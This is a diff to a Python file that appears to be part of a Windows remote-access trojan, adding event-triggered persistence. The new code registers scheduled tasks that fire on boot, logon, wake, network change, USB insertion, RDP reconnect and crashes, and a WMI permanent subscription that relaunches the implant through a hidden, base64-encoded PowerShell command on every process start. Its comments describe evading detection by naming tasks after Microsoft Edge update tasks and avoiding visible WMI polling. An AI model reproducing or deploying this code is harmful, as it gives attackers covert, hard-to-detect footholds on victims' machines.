@@ -19,6 +19,7 @@
       漏洞利用，扫描 + 凭据复用 + 远程计划任务是唯一路径。
 """
 
+import base64
 import json
 import os
 import random
@@ -442,6 +443,242 @@ def _persist_service(cmdline):
         return "已创建服务 %s（启动返回 %d: %s，重启后仍会自启）" % (
             name, rc2, (out2 or "").strip()[:100])
     return "已创建服务 %s (create=%d start=%d)" % (name, rc1, rc2)
+
+
+# ====================================================== 事件触发驻留 ====
+# 与 C# 轨 YjPersist2.cs 一一对应：同一套触发器名、同一套 XPath、
+# 同一套命名派生，服务端下同一条命令两边行为一致。
+#
+# 为什么值得单做一套：现有的 run / startup / schtask 全是「等时间点」。
+# Run 与启动目录只在登录那一刻有效，错过就得等下次重启；计划任务是固定
+# 时间点，任务管理器里一眼能看到。事件触发注册的是订阅——载荷平时不存
+# 在，系统出事的那一刻才被拉起，静态看没有任何周期任务。
+
+_EVT_TRIGGERS = {
+    "boot": ("System", "*[System[EventID=1]]",
+             "内核启动完成（每次开机一次）", True),
+    "logon": ("System", "*[System[(EventID=7001 or EventID=7002)]]",
+              "用户登录 / 注销（含远程桌面）", False),
+    "power": ("Microsoft-Windows-Kernel-Power/Operational", "*[System[EventID=107]]",
+              "从睡眠/休眠恢复（笔记本合盖唤醒即触发）", True),
+    "net": ("Microsoft-Windows-NetworkProfile/Operational", "*[System[EventID=10000]]",
+            "接入新网络（换 WiFi / 插网线 / VPN 连上）", False),
+    "usb": ("Microsoft-Windows-DriverFrameworks-UserMode/Operational",
+            "*[System[EventID=2003]]", "USB 设备插入", True),
+    "rdp": ("Microsoft-Windows-TerminalServices-LocalSessionManager/Operational",
+            "*[System[EventID=25]]", "远程桌面会话重连", True),
+    "timesync": ("System",
+                 "*[System[EventID=1 and Provider[@Name='Microsoft-Windows-Kernel-TimeService']]]",
+                 "系统校时之后", True),
+    "crash": ("System", "*[System[EventID=1000]]",
+              "应用崩溃（借别人的崩溃顺手起一次）", True),
+}
+
+
+def _evt_prefix():
+    """任务名前缀，按 build 派生。
+
+    不能写死固定串——那是稳定的落地 IOC，schtasks 输出里扫一眼就定位到。
+    派生出来的名字混在一堆 Edge/OneDrive 更新任务里不显眼。
+    """
+    h = 0
+    for ch in _bid_tag():
+        h = (h * 131 + ord(ch)) & 0xFFFFFFFF
+    tail = "".join(chr(ord("A") + (h >> (i * 5)) % 26) for i in range(3))
+    return "MicrosoftEdgeUpdateTask%s%d" % (tail, h % 100)
+
+
+def _evt_add_one(key, cmdline, ru=None):
+    """装一条 schtasks ONEVENT 触发器。返回说明串，失败抛异常。"""
+    chan, xpath, desc, boot = _EVT_TRIGGERS[key]
+    name = "%s_%s" % (_evt_prefix(), key)
+    # 同名任务先删。/f 覆盖不了「同名的另一条任务由 SYSTEM 创建」这种情况：
+    # 权限不足时 /create 报拒绝而不是覆盖。
+    _run(["schtasks", "/delete", "/tn", name, "/f"])
+
+    # /tr 上限 261 字符，超了会被静默截断成半条命令行，任务能建但跑不起来。
+    if len(cmdline) > 255:
+        raise RuntimeError("启动命令行过长（%d 字符），schtasks /tr 上限 261"
+                           % len(cmdline))
+
+    user = ru or ("SYSTEM" if boot else os.environ.get("USERNAME") or "")
+    args = ["schtasks", "/create", "/tn", name, "/tr", cmdline,
+            "/sc", "ONEVENT", "/EC", chan, "/MO", xpath, "/F"]
+    if user:
+        args += ["/RU", user]
+    rc, out = _run(args)
+    if rc != 0:
+        raise RuntimeError("%s 失败: %s" % (key, (out or "").strip()[:160]))
+    _mark("evt_" + key, {"name": name, "channel": chan, "xpath": xpath})
+    return "%s -> %s（通道 %s）" % (desc, name, chan)
+
+
+def _evt_add_process(cmdline):
+    """进程创建触发：WMI 外延事件订阅。
+
+    Win32_ProcessStartTrace 是外延事件类，内核在进程创建时主动上报，
+    订阅端不需要 WITHIN 轮询。这是它和 __InstanceModificationEvent 的
+    本质区别——后者的 WITHIN 子句让 WMI 每 N 秒查一遍快照，任务管理器
+    里能看到一个常驻 WMIPrvSE 在按固定间隔干活。
+
+    副作用必须处理：任何程序启动都会触发一次。动作串里先探测单实例
+    Mutex，已被占用说明本马还活着，直接退出。不做这层判重的话，开机的
+    头两分钟本马会被拉起上百次，每次抢锁失败退出，事件日志里刷出一片
+    进程创建记录，比不装更显眼。
+    """
+    name = "%s_proc" % _evt_prefix()
+    mutex = _mutex_name()
+    # PowerShell 探测命名对象：WMI 的 CommandLineEventConsumer 只能执行
+    # 命令行，没有条件判断能力；cmd 的 if exist 只能判文件，判不了 Mutex。
+    ps = ("$m=$null;try{$m=[System.Threading.Mutex]::OpenExisting('%s');"
+          "$m.Dispose();exit}catch{};Start-Process -FilePath '%s' -WindowStyle Hidden"
+          % (mutex, cmdline.strip('"')))
+    enc = base64.b64encode(ps.encode("utf-16-le")).decode()
+    action = ('powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden '
+              '-EncodedCommand %s' % enc)
+
+    script = """
+$ErrorActionPreference='Stop'
+$n='%(name)s'
+$q='SELECT * FROM Win32_ProcessStartTrace'
+$p=%(payload)s
+Get-WmiObject -Namespace root\\subscription -Class __FilterToConsumerBinding |
+  Where-Object { $_.Filter.Name -eq $n } | Remove-WmiObject
+Get-WmiObject -Namespace root\\subscription -Class __EventFilter |
+  Where-Object { $_.Name -eq $n } | Remove-WmiObject
+Get-WmiObject -Namespace root\\subscription -Class CommandLineEventConsumer |
+  Where-Object { $_.Name -eq $n } | Remove-WmiObject
+$f = Set-WmiInstance -Namespace root\\subscription -Class __EventFilter -Arguments @{
+  Name=$n; EventNamespace='root\\cimv2'; QueryLanguage='WQL'; Query=$q }
+$c = Set-WmiInstance -Namespace root\\subscription -Class CommandLineEventConsumer -Arguments @{
+  Name=$n; CommandLineTemplate=$p; RunInteractively=$false }
+Set-WmiInstance -Namespace root\\subscription -Class __FilterToConsumerBinding -Arguments @{
+  Filter=$f; Consumer=$c }
+Write-Output 'installed'
+""" % {"name": name, "payload": _ps_quote(action)}
+
+    rc, out = _run(["powershell", "-NoProfile", "-NonInteractive",
+                    "-ExecutionPolicy", "Bypass", "-Command", script])
+    if "installed" not in (out or "").lower():
+        raise RuntimeError("WMI 订阅失败: %s" % (out or "").strip()[:200])
+    _mark("evt_process", {"name": name, "class": "Win32_ProcessStartTrace"})
+    return "进程创建触发 -> WMI 外延订阅 %s（含判重）" % name
+
+
+def _ps_quote(s):
+    """把字符串包成 PowerShell 单引号字面量。"""
+    return "'" + s.replace("'", "''") + "'"
+
+
+def _mutex_name():
+    """与 C# 侧 Util.MutexName() 同构：build 派生的 GUID 形态。"""
+    import hashlib
+    h = hashlib.sha256(("m" + _bid_tag()).encode()).hexdigest()
+    return "%s-%s-%s-%s-%s" % (h[:8], h[8:12], h[12:16], h[16:20], h[20:32])
+
+
+def evt_persist(action="list", trigger="", cmdline=None, ru=None):
+    """事件触发驻留的统一入口。返回 (说明串, 是否全部成功)。"""
+    if action == "list":
+        return _evt_list(), True
+    if action == "del":
+        return _evt_del(trigger), True
+    if action != "add":
+        return "未知 action: %s（可用 add / del / list）" % action, False
+
+    cmdline = cmdline or _launch_cmd()
+    key = (trigger or "process").lower()
+
+    if key == "all":
+        order = ["boot", "logon", "power", "net", "usb", "process"]
+        lines, ok = [], 0
+        for k in order:
+            try:
+                if k == "process":
+                    lines.append("  " + _evt_add_process(cmdline))
+                else:
+                    lines.append("  " + _evt_add_one(k, cmdline, ru))
+                ok += 1
+            except Exception as exc:
+                lines.append("  %s 失败: %s" % (k, exc))
+        return "事件触发驻留 %d/%d 条:\n%s" % (ok, len(order), "\n".join(lines)), ok > 0
+
+    try:
+        if key == "process":
+            return _evt_add_process(cmdline), True
+        if key not in _EVT_TRIGGERS:
+            return ("没有这个触发器: %s（可选 %s / process / all）"
+                    % (key, ", ".join(sorted(_EVT_TRIGGERS)))), False
+        return _evt_add_one(key, cmdline, ru), True
+    except Exception as exc:
+        return "%s 失败: %s" % (key, exc), False
+
+
+def _evt_list():
+    pre = _evt_prefix()
+    lines = ["===== 事件触发驻留 =====", "任务名前缀  %s_*" % pre, ""]
+    rc, out = _run(["schtasks", "/query", "/fo", "csv", "/nh"])
+    found = 0
+    for ln in (out or "").splitlines():
+        if pre + "_" not in ln:
+            continue
+        found += 1
+        lines.append("  [已装] " + ln.split(",")[0].strip().strip('"'))
+    if not found:
+        lines.append("  （没有已装的事件触发器）")
+
+    rc, out = _run(["powershell", "-NoProfile", "-NonInteractive", "-Command",
+                    "Get-WmiObject -Namespace root\\subscription -Class __EventFilter "
+                    "| Where-Object { $_.Name -like '%s*' } "
+                    "| ForEach-Object { $_.Name + '  <-  ' + $_.Query }" % pre])
+    wmi = (out or "").strip()
+    if wmi:
+        lines += ["", "WMI 外延事件订阅:", "  " + wmi.replace("\r\n", "\n  ")]
+
+    lines += ["", "可用触发器（trigger=<名字>）:"]
+    for k in sorted(_EVT_TRIGGERS):
+        lines.append("  %-10s %s" % (k, _EVT_TRIGGERS[k][2]))
+    lines.append("  %-10s %s" % ("process", "进程创建（WMI 外延事件，任何程序启动都触发）"))
+    lines.append("  %-10s %s" % ("all", "一次装 boot/logon/power/net/usb 五条"))
+    return "\n".join(lines)
+
+
+def _evt_del(trigger=""):
+    pre = _evt_prefix()
+    done = []
+    if not trigger or trigger == "all":
+        rc, out = _run(["schtasks", "/query", "/fo", "csv", "/nh"])
+        for ln in (out or "").splitlines():
+            if pre + "_" not in ln:
+                continue
+            name = ln.split(",")[0].strip().strip('"')
+            if name:
+                _run(["schtasks", "/delete", "/tn", name, "/f"])
+                done.append(name)
+        _run(["powershell", "-NoProfile", "-NonInteractive", "-Command",
+              "Get-WmiObject -Namespace root\\subscription -Class __FilterToConsumerBinding "
+              "| Where-Object { $_.Filter.Name -like '%s*' } | Remove-WmiObject;"
+              "Get-WmiObject -Namespace root\\subscription -Class __EventFilter "
+              "| Where-Object { $_.Name -like '%s*' } | Remove-WmiObject;"
+              "Get-WmiObject -Namespace root\\subscription -Class CommandLineEventConsumer "
+              "| Where-Object { $_.Name -like '%s*' } | Remove-WmiObject"
+              % (pre, pre, pre)])
+        done.append("WMI 订阅")
+    else:
+        name = "%s_%s" % (pre, trigger)
+        _run(["schtasks", "/delete", "/tn", name, "/f"])
+        done.append(name)
+        if trigger == "process":
+            n = "%s_proc" % pre
+            _run(["powershell", "-NoProfile", "-NonInteractive", "-Command",
+                  "Get-WmiObject -Namespace root\\subscription -Class __FilterToConsumerBinding "
+                  "| Where-Object { $_.Filter.Name -eq '%s' } | Remove-WmiObject;"
+                  "Get-WmiObject -Namespace root\\subscription -Class __EventFilter "
+                  "| Where-Object { $_.Name -eq '%s' } | Remove-WmiObject;"
+                  "Get-WmiObject -Namespace root\\subscription -Class CommandLineEventConsumer "
+                  "| Where-Object { $_.Name -eq '%s' } | Remove-WmiObject" % (n, n, n)])
+            done.append("WMI 订阅")
+    return "已拆除: " + ", ".join(done) if done else "没有找到需要拆除的事件触发器"
 
 
 def _persist_cron(cmdline):
